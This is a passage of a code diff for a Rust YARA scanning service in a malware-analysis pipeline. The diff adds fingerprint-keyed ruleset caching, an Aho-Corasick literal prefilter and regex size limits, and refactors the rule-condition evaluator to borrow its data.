@@ -1,12 +1,16 @@
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, HashMap};
+use std::sync::atomic::{AtomicU64, Ordering};
+use std::sync::{Arc, OnceLock, RwLock};
 
+use aho_corasick::{AhoCorasick, AhoCorasickBuilder, MatchKind};
 use async_trait::async_trait;
-use chrono::Utc;
+use chrono::{DateTime, Utc};
 use gantry_models::{
     ServiceSpec, ServiceStage, Signature, SignatureStatus, Stats, DEFAULT_CLASSIFICATION,
 };
-use regex::bytes::RegexBuilder;
+use regex::bytes::{Regex, RegexBuilder};
 use serde::Serialize;
+use sha2::{Digest, Sha256};
 
 use crate::sdk::{
     heuristic_def, section_heuristic, service_spec, GantryService, ResultBuilder, SectionBuilder,
@@ -20,6 +24,7 @@ const MAX_HEX_JUMP: usize = 4096;
 const MAX_HEX_STEPS: usize = 50_000;
 const MAX_HEX_TOTAL_STEPS: usize = 500_000;
 const MAX_COND_DEPTH: usize = 64;
+const MAX_REGEX_SIZE_LIMIT: usize = 2 * 1024 * 1024;
 
 /// Parsed YARA metadata value.
 #[derive(Debug, Clone, PartialEq, Eq)]
@@ -101,13 +106,523 @@ struct YaraMatchRow {
     snippet: String,
 }
 
+type RulesetCache = RwLock<Option<(u64, Arc<CompiledYaraRuleset>)>>;
+
 /// Pure-Rust YARA scanning service evaluating deployed `Signature` rules.
+///
+/// Caches a pre-compiled [`CompiledYaraRuleset`] (parsed rules, pre-compiled
+/// regexes, pre-tokenized conditions, and a single-pass Aho-Corasick prefilter)
+/// keyed by a deterministic fingerprint of the deployed YARA signatures.
 #[derive(Debug, Default, Clone)]
-pub struct YaraScannerService;
+pub struct YaraScannerService {
+    cache: Arc<RulesetCache>,
+    compile_count: Arc<AtomicU64>,
+}
 
 impl YaraScannerService {
     pub fn new() -> Self {
-        Self
+        Self::default()
+    }
+
+    /// Returns how many times this scanner instance has compiled a YARA ruleset.
+    pub fn compile_count(&self) -> u64 {
+        self.compile_count.load(Ordering::Relaxed)
+    }
+
+    fn get_or_compile_ruleset(&self, signatures: &[Signature]) -> Arc<CompiledYaraRuleset> {
+        let fingerprint = compute_signatures_fingerprint(signatures);
+
+        {
+            let guard = self.cache.read().unwrap_or_else(|e| e.into_inner());
+            if let Some((cached_fp, ref ruleset)) = *guard {
+                if cached_fp == fingerprint {
+                    return Arc::clone(ruleset);
+                }
+            }
+        }
+
+        let mut guard = self.cache.write().unwrap_or_else(|e| e.into_inner());
+        if let Some((cached_fp, ref ruleset)) = *guard {
+            if cached_fp == fingerprint {
+                return Arc::clone(ruleset);
+            }
+        }
+
+        let compiled = Arc::new(CompiledYaraRuleset::compile_signatures(signatures));
+        self.compile_count.fetch_add(1, Ordering::Relaxed);
+        *guard = Some((fingerprint, Arc::clone(&compiled)));
+        compiled
+    }
+}
+
+fn is_deployed_yara_signature(sig: &Signature) -> bool {
+    sig.status == SignatureStatus::Deployed
+        && (sig.sig_type.is_empty() || sig.sig_type.eq_ignore_ascii_case("yara"))
+}
+
+fn update_len_prefixed(hasher: &mut Sha256, bytes: &[u8]) {
+    hasher.update((bytes.len() as u64).to_le_bytes());
+    hasher.update(bytes);
+}
+
+/// Compute a fast deterministic `u64` cache fingerprint over all deployed YARA signatures.
+pub fn compute_signatures_fingerprint(signatures: &[Signature]) -> u64 {
+    let mut hasher = Sha256::new();
+    let mut count = 0u64;
+    for sig in signatures {
+        if !is_deployed_yara_signature(sig) {
+            continue;
+        }
+        count += 1;
+        update_len_prefixed(&mut hasher, sig.id.as_bytes());
+        update_len_prefixed(&mut hasher, sig.name.as_bytes());
+        hasher.update(sig.last_modified.timestamp().to_le_bytes());
+        hasher.update(sig.last_modified.timestamp_subsec_nanos().to_le_bytes());
+        let status_tag: u8 = match sig.status {
+            SignatureStatus::Deployed => 1,
+            SignatureStatus::Noisy => 2,
+            SignatureStatus::Disabled => 3,
+        };
+        hasher.update([status_tag]);
+        update_len_prefixed(&mut hasher, sig.data.as_bytes());
+        update_len_prefixed(&mut hasher, sig.source.as_bytes());
+        update_len_prefixed(&mut hasher, sig.classification.as_bytes());
+        match &sig.description {
+            Some(desc) => {
+                hasher.update([1u8]);
+                update_len_prefixed(&mut hasher, desc.as_bytes());
+            }
+            None => hasher.update([0u8]),
+        }
+    }
+    hasher.update(count.to_le_bytes());
+    let digest = hasher.finalize();
+    u64::from_le_bytes([
+        digest[0], digest[1], digest[2], digest[3], digest[4], digest[5], digest[6], digest[7],
+    ])
+}
+
+#[derive(Debug, Clone)]
+struct CompiledSignatureMeta {
+    source: String,
+    classification: String,
+    description: Option<String>,
+}
+
+impl Default for CompiledSignatureMeta {
+    fn default() -> Self {
+        Self {
+            source: "yara".to_string(),
+            classification: DEFAULT_CLASSIFICATION.to_string(),
+            description: None,
+        }
+    }
+}
+
+#[derive(Debug)]
+struct LiteralTarget {
+    slot: usize,
+    exact_bytes: Vec<u8>,
+    nocase: bool,
+    fullword: bool,
+}
+
+#[derive(Debug)]
+enum CompiledString {
+    /// Matched via the shared Aho-Corasick automaton (text ascii/wide or pure-byte hex).
+    AhoCorasick {
+        ascii_slot: Option<usize>,
+        wide_slot: Option<usize>,
+    },
+    /// Hex pattern with wildcards, masked nibbles, or jumps (bounded backtracking matcher).
+    Hex(Vec<HexToken>),
+    /// Pre-compiled regex (`None` if compilation failed or exceeded `MAX_REGEX_SIZE_LIMIT`).
+    Regex { regex: Option<Regex>, wide: bool },
+}
+
+#[derive(Debug)]
+struct CompiledRule {
+    rule: YaraRule,
+    sig_meta: CompiledSignatureMeta,
+    string_order: Vec<String>,
+    condition_tokens: Result<Vec<CondTok>, String>,
+    compiled_strings: Vec<CompiledString>,
+}
+
+/// Pre-compiled YARA ruleset storing parsed rules, pre-compiled regexes,
+/// pre-tokenized conditions, and an Aho-Corasick multi-pattern prefilter for
+/// single-pass literal/ASCII/nocase/wide byte matching.
+#[derive(Debug)]
+pub struct CompiledYaraRuleset {
+    rules: Vec<CompiledRule>,
+    ac: Option<AhoCorasick>,
+    targets_by_pattern: Vec<Vec<LiteralTarget>>,
+    num_slots: usize,
+    regex_count: usize,
+}
+
+impl CompiledYaraRuleset {
+    /// Compile already-parsed [`YaraRule`]s into a reusable ruleset.
+    pub fn compile(rules: Vec<YaraRule>) -> Self {
+        let entries = rules
+            .into_iter()
+            .map(|r| (r, CompiledSignatureMeta::default()))
+            .collect();
+        Self::compile_entries(entries)
+    }
+
+    /// Parse and compile all deployed YARA [`Signature`]s into a reusable ruleset.
+    pub fn compile_signatures(signatures: &[Signature]) -> Self {
+        let mut entries = Vec::new();
+        for sig in signatures {
+            if !is_deployed_yara_signature(sig) {
+                continue;
+            }
+            let parsed = match parse_yara_rules(&sig.data) {
+                Ok(r) => r,
+                Err(e) => {
+                    tracing::warn!(
+                        signature = %sig.name,
+                        error = %e,
+                        "skipping malformed YARA signature"
+                    );
+                    continue;
+                }
+            };
+            let meta = CompiledSignatureMeta {
+                source: sig.source.clone(),
+                classification: sig.classification.clone(),
+                description: sig.description.clone(),
+            };
+            for rule in parsed {
+                entries.push((rule, meta.clone()));
+            }
+        }
+        Self::compile_entries(entries)
+    }
+
+    fn compile_entries(entries: Vec<(YaraRule, CompiledSignatureMeta)>) -> Self {
+        let mut pattern_to_id: HashMap<Vec<u8>, usize> = HashMap::new();
+        let mut patterns: Vec<Vec<u8>> = Vec::new();
+        let mut targets_by_pattern: Vec<Vec<LiteralTarget>> = Vec::new();
+        let mut num_slots = 0usize;
+        let mut regex_count = 0usize;
+        let mut compiled_rules = Vec::with_capacity(entries.len());
+
+        let mut register_literal = |exact_bytes: Vec<u8>, nocase: bool, fullword: bool| -> usize {
+            let slot = num_slots;
+            num_slots += 1;
+            let lower_key: Vec<u8> = exact_bytes.iter().map(u8::to_ascii_lowercase).collect();
+            let pid = if let Some(&existing) = pattern_to_id.get(&lower_key) {
+                existing
+            } else {
+                let next_id = patterns.len();
+                pattern_to_id.insert(lower_key.clone(), next_id);
+                patterns.push(lower_key);
+                targets_by_pattern.push(Vec::new());
+                next_id
+            };
+            targets_by_pattern[pid].push(LiteralTarget {
+                slot,
+                exact_bytes,
+                nocase,
+                fullword,
+            });
+            slot
+        };
+
+        for (rule, sig_meta) in entries {
+            let string_order: Vec<String> = rule.strings.iter().map(|s| s.id.clone()).collect();
+            let condition_tokens = tokenize_condition(&rule.condition);
+            let mut compiled_strings = Vec::with_capacity(rule.strings.len());
+
+            for def in &rule.strings {
+                match &def.kind {
+                    StringPatternKind::Text {
+                        bytes,
+                        nocase,
+                        ascii,
+                        wide,
+                        fullword,
+                    } => {
+                        if bytes.is_empty() {
+                            compiled_strings.push(CompiledString::AhoCorasick {
+                                ascii_slot: None,
+                                wide_slot: None,
+                            });
+                            continue;
+                        }
+                        let ascii_slot = if *ascii {
+                            Some(register_literal(bytes.clone(), *nocase, *fullword))
+                        } else {
+                            None
+                        };
+                        let wide_slot = if *wide {
+                            let mut wide_bytes = Vec::with_capacity(bytes.len() * 2);
+                            for &b in bytes {
+                                wide_bytes.push(b);
+                                wide_bytes.push(0x00);
+                            }
+                            Some(register_literal(wide_bytes, *nocase, *fullword))
+                        } else {
+                            None
+                        };
+                        compiled_strings.push(CompiledString::AhoCorasick {
+                            ascii_slot,
+                            wide_slot,
+                        });
+                    }
+                    StringPatternKind::Hex(tokens) => {
+                        if !tokens.is_empty()
+                            && tokens.iter().all(|t| matches!(t, HexToken::Byte(_)))
+                        {
+                            let exact_bytes: Vec<u8> = tokens
+                                .iter()
+                                .map(|t| match t {
+                                    HexToken::Byte(b) => *b,
+                                    _ => unreachable!(),
+                                })
+                                .collect();
+                            let ascii_slot = Some(register_literal(exact_bytes, false, false));
+                            compiled_strings.push(CompiledString::AhoCorasick {
+                                ascii_slot,
+                                wide_slot: None,
+                            });
+                        } else {
+                            compiled_strings.push(CompiledString::Hex(tokens.clone()));
+                        }
+                    }
+                    StringPatternKind::Regex {
+                        pattern,
+                        nocase,
+                        wide,
+                    } => {
+                        let compiled = match compile_yara_regex(pattern, *nocase) {
+                            Ok(re) => {
+                                regex_count += 1;
+                                Some(re)
+                            }
+                            Err(e) => {
+                                tracing::warn!(
+                                    rule = %rule.name,
+                                    string = %def.id,
+                                    error = %e,
+                                    "skipping invalid or oversized YARA regex"
+                                );
+                                None
+                            }
+                        };
+                        compiled_strings.push(CompiledString::Regex {
+                            regex: compiled,
+                            wide: *wide,
+                        });
+                    }
+                }
+            }
+
+            compiled_rules.push(CompiledRule {
+                rule,
+                sig_meta,
+                string_order,
+                condition_tokens,
+                compiled_strings,
+            });
+        }
+
+        let ac = if patterns.is_empty() {
+            None
+        } else {
+            match AhoCorasickBuilder::new()
+                .ascii_case_insensitive(true)
+                .match_kind(MatchKind::Standard)
+                .build(&patterns)
+            {
+                Ok(automaton) => Some(automaton),
+                Err(e) => {
+                    tracing::warn!(
+                        pattern_count = patterns.len(),
+                        error = %e,
+                        "failed to build Aho-Corasick automaton; falling back to literal scan"
+                    );
+                    None
+                }
+            }
+        };
+
+        Self {
+            rules: compiled_rules,
+            ac,
+            targets_by_pattern,
+            num_slots,
+            regex_count,
+        }
+    }
+
+    /// Number of compiled YARA rules in this ruleset.
+    pub fn rule_count(&self) -> usize {
+        self.rules.len()
+    }
+
+    /// Number of deduplicated byte literal patterns indexed in the Aho-Corasick automaton.
+    pub fn literal_pattern_count(&self) -> usize {
+        self.targets_by_pattern.len()
+    }
+
+    /// Number of pre-compiled regex patterns stored in this ruleset.
+    pub fn regex_count(&self) -> usize {
+        self.regex_count
+    }
+
+    /// Scan `data` against every compiled rule in this ruleset.
+    pub fn scan(&self, data: &[u8]) -> Vec<RuleMatch> {
+        self.scan_with_meta(data)
+            .into_iter()
+            .map(|(hit, _)| hit)
+            .collect()
+    }
+
+    fn scan_with_meta(&self, data: &[u8]) -> Vec<(RuleMatch, CompiledSignatureMeta)> {
+        let mut slot_hits: Vec<Vec<(usize, usize)>> = vec![Vec::new(); self.num_slots];
+
+        if let Some(ac) = &self.ac {
+            for m in ac.find_overlapping_iter(data) {
+                let start = m.start();
+                let end = m.end();
+                let pid = m.pattern().as_usize();
+                for target in &self.targets_by_pattern[pid] {
+                    let hits = &mut slot_hits[target.slot];
+                    if hits.len() >= MAX_MATCHES_PER_STRING {
+                        continue;
+                    }
+                    if !target.nocase && &data[start..end] != target.exact_bytes.as_slice() {
+                        continue;
+                    }
+                    if target.fullword {
+                        let left_ok = start == 0 || !is_word_byte(data[start - 1]);
+                        let right_ok = end == data.len() || !is_word_byte(data[end]);
+                        if !left_ok || !right_ok {
+                            continue;
+                        }
+                    }
+                    hits.push((start, end - start));
+                }
+            }
+        } else if !self.targets_by_pattern.is_empty() {
+            for targets in &self.targets_by_pattern {
+                for target in targets {
+                    let mut tmp = Vec::new();
+                    find_literal_matches(
+                        data,
+                        &target.exact_bytes,
+                        target.nocase,
+                        target.fullword,
+                        "",
+                        &mut tmp,
+                    );
+                    slot_hits[target.slot].extend(tmp.into_iter().map(|m| (m.offset, m.length)));
+                }
+            }
+        }
+
+        let mut results = Vec::new();
+        for compiled in &self.rules {
+            let toks = match &compiled.condition_tokens {
+                Ok(t) => t,
+                Err(e) => {
+                    tracing::warn!(
+                        rule = %compiled.rule.name,
+                        error = %e,
+                        "YARA rule evaluation failed"
+                    );
+                    continue;
+                }
+            };
+
+            let mut match_map: BTreeMap<&str, Vec<MatchEntry>> = BTreeMap::new();
+            for (def, compiled_str) in compiled.rule.strings.iter().zip(&compiled.compiled_strings)
+            {
+                let mut entries = Vec::new();
+                match compiled_str {
+                    CompiledString::AhoCorasick {
+                        ascii_slot,
+                        wide_slot,
+                    } => {
+                        if let Some(slot) = *ascii_slot {
+                            for &(offset, length) in &slot_hits[slot] {
+                                entries.push(MatchEntry::Span { offset, length });
+                                if entries.len() >= MAX_MATCHES_PER_STRING {
+                                    break;
+                                }
+                            }
+                        }
+                        if let Some(slot) = *wide_slot {
+                            if entries.len() < MAX_MATCHES_PER_STRING {
+                                for &(offset, length) in &slot_hits[slot] {
+                                    entries.push(MatchEntry::Span { offset, length });
+                                    if entries.len() >= MAX_MATCHES_PER_STRING {
+                                        break;
+                                    }
+                                }
+                            }
+                        }
+                    }
+                    CompiledString::Hex(tokens) => {
+                        for m in find_hex_matches(tokens, &def.id, data) {
+                            entries.push(MatchEntry::Full(m));
+                        }
+                    }
+                    CompiledString::Regex { regex, wide } => {
+                        if let Some(re) = regex {
+                            for m in find_regex_matches_compiled(re, *wide, &def.id, data) {
+                                entries.push(MatchEntry::Full(m));
+                            }
+                        }
+                    }
+                }
+                if entries.is_empty() {
+                    match_map.remove(def.id.as_str());
+                } else {
+                    match_map.insert(def.id.as_str(), entries);
+                }
+            }
+
+            let mut eval = CondEval {
+                toks,
+                pos: 0,
+                depth: 0,
+                data,
+                string_order: &compiled.string_order,
+                matches: &match_map,
+            };
+            match eval.parse_or() {
+                Ok(val) if val.as_bool() => {
+                    let mut flat = Vec::new();
+                    for (id, hits) in match_map {
+                        for entry in hits {
+                            flat.push(entry.into_string_match(id, data));
+                        }
+                    }
+                    flat.sort_by_key(|m| m.offset);
+                    results.push((
+                        RuleMatch {
+                            rule: compiled.rule.clone(),
+                            matches: flat,
+                        },
+                        compiled.sig_meta.clone(),
+                    ));
+                }
+                Ok(_) => {}
+                Err(e) => {
+                    tracing::warn!(
+                        rule = %compiled.rule.name,
+                        error = %e,
+                        "YARA rule evaluation failed"
+                    );
+                }
+            }
+        }
+
+        results
     }
 }
 
@@ -958,6 +1473,86 @@ fn match_hex_from(
     }
 }
 
+fn compile_yara_regex(pattern: &str, nocase: bool) -> Result<Regex, regex::Error> {
+    RegexBuilder::new(pattern)
+        .case_insensitive(nocase)
+        .unicode(false)
+        .size_limit(MAX_REGEX_SIZE_LIMIT)
+        .dfa_size_limit(MAX_REGEX_SIZE_LIMIT)
+        .build()
+}
+
+fn find_hex_matches(tokens: &[HexToken], id: &str, data: &[u8]) -> Vec<StringMatch> {
+    let mut matches = Vec::new();
+    if tokens.is_empty() {
+        return matches;
+    }
+    let mut total_steps = 0usize;
+    for i in 0..data.len() {
+        if total_steps >= MAX_HEX_TOTAL_STEPS {
+            break;
+        }
+        // Fast-path filter on first token to avoid entering recursive matcher unnecessarily
+        match tokens[0] {
+            HexToken::Byte(b) if data[i] != b => continue,
+            HexToken::Masked(val, mask) if (data[i] & mask) != val => continue,
+            _ => {}
+        }
+        let mut steps = 0usize;
+        let hit = match_hex_from(data, i, tokens, &mut steps);
+        total_steps = total_steps.saturating_add(steps);
+        if let Some(end) = hit {
+            let len = end.saturating_sub(i);
+            matches.push(StringMatch {
+                id: id.to_string(),
+                offset: i,
+                length: len,
+                snippet: format_snippet(data, i, len),
+            });
+            if matches.len() >= MAX_MATCHES_PER_STRING {
+                break;
+            }
+        }
+    }
+    matches
+}
+
+fn find_regex_matches_compiled(re: &Regex, wide: bool, id: &str, data: &[u8]) -> Vec<StringMatch> {
+    let mut matches = Vec::new();
+    for m in re.find_iter(data) {
+        matches.push(StringMatch {
+            id: id.to_string(),
+            offset: m.start(),
+            length: m.len(),
+            snippet: format_snippet(data, m.start(), m.len()),
+        });
+        if matches.len() >= MAX_MATCHES_PER_STRING {
+            break;
+        }
+    }
+    if wide && matches.len() < MAX_MATCHES_PER_STRING {
+        // Also check simple UTF-16LE stripped view
+        let ascii_view: Vec<u8> = data
+            .as_chunks::<2>()
+            .0
+            .iter()
+            .filter_map(|c| if c[1] == 0 { Some(c[0]) } else { None })
+            .collect();
+        for m in re.find_iter(&ascii_view) {
+            matches.push(StringMatch {
+                id: id.to_string(),
+                offset: m.start() * 2,
+                length: m.len() * 2,
+                snippet: format_snippet(&ascii_view, m.start(), m.len()),
+            });
+            if matches.len() >= MAX_MATCHES_PER_STRING {
+                break;
+            }
+        }
+    }
+    matches
+}
+
 fn find_string_matches(def: &YaraStringDef, data: &[u8]) -> Vec<StringMatch> {
     let mut matches = Vec::new();
     match &def.kind {
@@ -981,78 +1576,15 @@ fn find_string_matches(def: &YaraStringDef, data: &[u8]) -> Vec<StringMatch> {
             }
         }
         StringPatternKind::Hex(tokens) => {
-            if tokens.is_empty() {
-                return matches;
-            }
-            let mut total_steps = 0usize;
-            for i in 0..data.len() {
-                if total_steps >= MAX_HEX_TOTAL_STEPS {
-                    break;
-                }
-                // Fast-path filter on first token to avoid entering recursive matcher unnecessarily
-                match tokens[0] {
-                    HexToken::Byte(b) if data[i] != b => continue,
-                    HexToken::Masked(val, mask) if (data[i] & mask) != val => continue,
-                    _ => {}
-                }
-                let mut steps = 0usize;
-                let hit = match_hex_from(data, i, tokens, &mut steps);
-                total_steps = total_steps.saturating_add(steps);
-                if let Some(end) = hit {
-                    let len = end.saturating_sub(i);
-                    matches.push(StringMatch {
-                        id: def.id.clone(),
-                        offset: i,
-                        length: len,
-                        snippet: format_snippet(data, i, len),
-                    });
-                    if matches.len() >= MAX_MATCHES_PER_STRING {
-                        break;
-                    }
-                }
-            }
+            matches = find_hex_matches(tokens, &def.id, data);
         }
         StringPatternKind::Regex {
             pattern,
             nocase,
             wide,
         } => {
-            if let Ok(re) = RegexBuilder::new(pattern)
-                .case_insensitive(*nocase)
-                .unicode(false)
-                .build()
-            {
-                for m in re.find_iter(data) {
-                    matches.push(StringMatch {
-                        id: def.id.clone(),
-                        offset: m.start(),
-                        length: m.len(),
-                        snippet: format_snippet(data, m.start(), m.len()),
-                    });
-                    if matches.len() >= MAX_MATCHES_PER_STRING {
-                        break;
-                    }
-                }
-                if *wide && matches.len() < MAX_MATCHES_PER_STRING {
-                    // Also check simple UTF-16LE stripped view
-                    let ascii_view: Vec<u8> = data
-                        .as_chunks::<2>()
-                        .0
-                        .iter()
-                        .filter_map(|c| if c[1] == 0 { Some(c[0]) } else { None })
-                        .collect();
-                    for m in re.find_iter(&ascii_view) {
-                        matches.push(StringMatch {
-                            id: def.id.clone(),
-                            offset: m.start() * 2,
-                            length: m.len() * 2,
-                            snippet: format_snippet(&ascii_view, m.start(), m.len()),
-                        });
-                        if matches.len() >= MAX_MATCHES_PER_STRING {
-                            break;
-                        }
-                    }
-                }
+            if let Ok(re) = compile_yara_regex(pattern, *nocase) {
+                matches = find_regex_matches_compiled(&re, *wide, &def.id, data);
             }
         }
     }
@@ -1223,13 +1755,40 @@ fn tokenize_condition(cond: &str) -> Result<Vec<CondTok>, String> {
     Ok(toks)
 }
 
+#[derive(Debug, Clone)]
+enum MatchEntry {
+    Span { offset: usize, length: usize },
+    Full(StringMatch),
+}
+
+impl MatchEntry {
+    fn offset(&self) -> usize {
+        match self {
+            Self::Span { offset, .. } => *offset,
+            Self::Full(m) => m.offset,
+        }
+    }
+
+    fn into_string_match(self, id: &str, data: &[u8]) -> StringMatch {
+        match self {
+            Self::Span { offset, length } => StringMatch {
+                id: id.to_string(),
+                offset,
+                length,
+                snippet: format_snippet(data, offset, length),
+            },
+            Self::Full(m) => m,
+        }
+    }
+}
+
 struct CondEval<'a> {
-    toks: Vec<CondTok>,
+    toks: &'a [CondTok],
     pos: usize,
     depth: usize,
     data: &'a [u8],
-    string_order: Vec<String>,
-    matches: &'a BTreeMap<String, Vec<StringMatch>>,
+    string_order: &'a [String],
+    matches: &'a BTreeMap<&'a str, Vec<MatchEntry>>,
 }
 
 #[derive(Debug, Clone, Copy)]
@@ -1255,13 +1814,12 @@ impl EvalVal {
 }
 
 impl<'a> CondEval<'a> {
-    fn peek(&self) -> Option<&CondTok> {
+    fn peek(&self) -> Option<&'a CondTok> {
         self.toks.get(self.pos)
     }
 
-    fn next(&mut self) -> Option<CondTok> {
-        if self.pos < self.toks.len() {
-            let t = self.toks[self.pos].clone();
+    fn next(&mut self) -> Option<&'a CondTok> {
+        if let Some(t) = self.toks.get(self.pos) {
             self.pos += 1;
             Some(t)
         } else {
@@ -1326,7 +1884,7 @@ impl<'a> CondEval<'a> {
                 | CondTok::Le
                 | CondTok::Gt
                 | CondTok::Ge),
-            ) => t.clone(),
+            ) => t,
             _ => return Ok(lhs),
         };
         self.next();
@@ -1350,17 +1908,17 @@ impl<'a> CondEval<'a> {
         if !matches!(self.next(), Some(CondTok::Of)) {
             return Err("expected 'of' after quantifier".to_string());
         }
-        let target_ids: Vec<String> = match self.next() {
-            Some(CondTok::Them) => self.string_order.clone(),
+        let target_ids: Vec<&'a str> = match self.next() {
+            Some(CondTok::Them) => self.string_order.iter().map(String::as_str).collect(),
             Some(CondTok::LParen) => {
                 let mut ids = Vec::new();
                 loop {
                     match self.next() {
-                        Some(CondTok::StringRef(s)) => ids.push(s),
+                        Some(CondTok::StringRef(s)) => ids.push(s.as_str()),
                         Some(CondTok::StringWild(prefix)) => {
-                            for candidate in &self.string_order {
-                                if candidate.starts_with(&prefix) {
-                                    ids.push(candidate.clone());
+                            for candidate in self.string_order {
+                                if candidate.starts_with(prefix.as_str()) {
+                                    ids.push(candidate.as_str());
                                 }
                             }
                         }
@@ -1386,12 +1944,7 @@ impl<'a> CondEval<'a> {
 
         let matched_count = target_ids
             .iter()
-            .filter(|id| {
-                self.matches
-                    .get(*id)
-                    .map(|v| !v.is_empty())
-                    .unwrap_or(false)
-            })
+            .filter(|&&id| self.matches.get(id).map(|v| !v.is_empty()).unwrap_or(false))
             .count();
 
         let ok = match quantifier {
@@ -1422,30 +1975,30 @@ impl<'a> CondEval<'a> {
             CondTok::StringRef(id) => {
                 let hit = self
                     .matches
-                    .get(&id)
+                    .get(id.as_str())
                     .map(|v| !v.is_empty())
                     .unwrap_or(false);
                 Ok(EvalVal::Bool(hit))
             }
             CondTok::StringCount(id) => {
-                let cnt = self.matches.get(&id).map(|v| v.len()).unwrap_or(0);
+                let cnt = self.matches.get(id.as_str()).map(|v| v.len()).unwrap_or(0);
                 Ok(EvalVal::Int(cnt as i64))
             }
             CondTok::StringOffset(id) => {
                 let off = self
                     .matches
-                    .get(&id)
+                    .get(id.as_str())
                     .and_then(|v| v.first())
-                    .map(|m| m.offset as i64)
+                    .map(|m| m.offset() as i64)
                     .unwrap_or(-1);
                 Ok(EvalVal::Int(off))
             }
-            q @ (CondTok::Any | CondTok::All | CondTok::NoneKw) => self.eval_of_set(&q),
+            q @ (CondTok::Any | CondTok::All | CondTok::NoneKw) => self.eval_of_set(q),
             CondTok::Int(n) => {
                 if matches!(self.peek(), Some(CondTok::Of)) {
-                    self.eval_of_set(&CondTok::Int(n))
+                    self.eval_of_set(&CondTok::Int(*n))
                 } else {
-                    Ok(EvalVal::Int(n))
+                    Ok(EvalVal::Int(*n))
                 }
             }
             CondTok::Ident(func) => {
@@ -1490,28 +2043,37 @@ impl<'a> CondEval<'a> {
 
 /// Evaluate a single parsed `YaraRule` against `data`, returning `Some(RuleMatch)` if matched.
 pub fn evaluate_rule(rule: &YaraRule, data: &[u8]) -> Result<Option<RuleMatch>, String> {
-    let mut match_map: BTreeMap<String, Vec<StringMatch>> = BTreeMap::new();
+    let mut match_map: BTreeMap<&str, Vec<MatchEntry>> = BTreeMap::new();
     let mut order = Vec::with_capacity(rule.strings.len());
     for def in &rule.strings {
         order.push(def.id.clone());
-        let hits = find_string_matches(def, data);
-        match_map.insert(def.id.clone(), hits);
+        let hits: Vec<MatchEntry> = find_string_matches(def, data)
+            .into_iter()
+            .map(MatchEntry::Full)
+            .collect();
+        if hits.is_empty() {
+            match_map.remove(def.id.as_str());
+        } else {
+            match_map.insert(def.id.as_str(), hits);
+        }
     }
 
     let toks = tokenize_condition(&rule.condition)?;
     let mut eval = CondEval {
-        toks,
+        toks: &toks,
         pos: 0,
         depth: 0,
         data,
-        string_order: order,
+        string_order: &order,
         matches: &match_map,
     };
     let result = eval.parse_or()?.as_bool();
     if result {
         let mut flat = Vec::new();
-        for hits in match_map.into_values() {
-            flat.extend(hits);
+        for (id, hits) in match_map {
+            for entry in hits {
+                flat.push(entry.into_string_match(id, data));
+            }
         }
         flat.sort_by_key(|m| m.offset);
         Ok(Some(RuleMatch {
@@ -1587,82 +2149,61 @@ impl GantryService for YaraScannerService {
         }
 
         let signatures = req.signatures.deployed_signatures();
+        let ruleset = self.get_or_compile_ruleset(&signatures);
         let mut out = ResultBuilder::new();
 
-        for sig in signatures {
-            if sig.status != SignatureStatus::Deployed {
-                continue;
-            }
-            if !sig.sig_type.is_empty() && !sig.sig_type.eq_ignore_ascii_case("yara") {
-                continue;
-            }
+        for (hit, sig_meta) in ruleset.scan_with_meta(data) {
+            let score = meta_score(&hit.rule.meta);
+            let attack_ids = meta_attack_ids(&hit.rule.meta);
+            let attack_refs: Vec<&str> = attack_ids.iter().map(String::as_str).collect();
+            let description = meta_str(&hit.rule.meta, &["description"])
+                .map(str::to_string)
+                .or_else(|| sig_meta.description.clone())
+                .unwrap_or_else(|| format!("Matched YARA rule {}", hit.rule.name));
 
-            let rules = match parse_yara_rules(&sig.data) {
-                Ok(r) => r,
-                Err(e) => {
-                    tracing::warn!(signature = %sig.name, error = %e, "skipping malformed YARA signature");
-                    continue;
-                }
-            };
+            let sig_tag = format!("{}.{}", sig_meta.source, hit.rule.name);
+            let mut sigs = BTreeMap::new();
+            sigs.insert(sig_tag.clone(), hit.matches.len().max(1) as u32);
 
-            for rule in rules {
-                match evaluate_rule(&rule, data) {
-                    Ok(Some(hit)) => {
-                        let score = meta_score(&hit.rule.meta);
-                        let attack_ids = meta_attack_ids(&hit.rule.meta);
-                        let attack_refs: Vec<&str> =
-                            attack_ids.iter().map(String::as_str).collect();
-                        let description = meta_str(&hit.rule.meta, &["description"])
-                            .map(str::to_string)
-                            .or_else(|| sig.description.clone())
-                            .unwrap_or_else(|| format!("Matched YARA rule {}", hit.rule.name));
+            let rows: Vec<YaraMatchRow> = hit
+                .matches
+                .iter()
+                .take(50)
+                .map(|m| YaraMatchRow {
+                    identifier: m.id.clone(),
+                    offset: format!("0x{:X}", m.offset),
+                    length: m.length,
+                    snippet: m.snippet.clone(),
+                })
+                .collect();
 
-                        let sig_tag = format!("{}.{}", sig.source, hit.rule.name);
-                        let mut sigs = BTreeMap::new();
-                        sigs.insert(sig_tag.clone(), hit.matches.len().max(1) as u32);
+            let mut sec = SectionBuilder::new(format!("YARA Match: {}", hit.rule.name))
+                .table(&rows)
+                .classification(sig_meta.classification)
+                .heuristic(section_heuristic(
+                    "YARA-1",
+                    "YARA Signature Match",
+                    score,
+                    &attack_refs,
+                    sigs,
+                    description,
+                ))
+                .tag("file.rule.yara", sig_tag);
 
-                        let rows: Vec<YaraMatchRow> = hit
-                            .matches
-                            .iter()
-                            .take(50)
-                            .map(|m| YaraMatchRow {
-                                identifier: m.id.clone(),
-                                offset: format!("0x{:X}", m.offset),
-                                length: m.length,
-                                snippet: m.snippet.clone(),
-                            })
-                            .collect();
+            let implant = meta_str(&hit.rule.meta, &["implant", "malware_family", "family"])
+                .unwrap_or(&hit.rule.name);
+            sec = sec.tag("attribution.implant", implant.to_string());
 
-                        let mut sec = SectionBuilder::new(format!("YARA Match: {}", hit.rule.name))
-                            .table(&rows)
-                            .classification(sig.classification.clone())
-                            .heuristic(section_heuristic(
-                                "YARA-1",
-                                "YARA Signature Match",
-                                score,
-                                &attack_refs,
-                                sigs,
-                                description,
-                            ))
-                            .tag("file.rule.yara", sig_tag);
-
-                        let implant =
-                            meta_str(&hit.rule.meta, &["implant", "malware_family", "family"])
-                                .unwrap_or(&hit.rule.name);
-                        sec = sec.tag("attribution.implant", implant.to_string());
-
-                        out.add_section(sec);
-                    }
-                    Ok(None) => {}
-                    Err(e) => {
-                        tracing::warn!(rule = %rule.name, error = %e, "YARA rule evaluation failed");
-                    }
-                }
-            }
+            out.add_section(sec);
         }
 
         Ok(out.build())
     }
+}
+
+fn builtin_signature_timestamp() -> DateTime<Utc> {
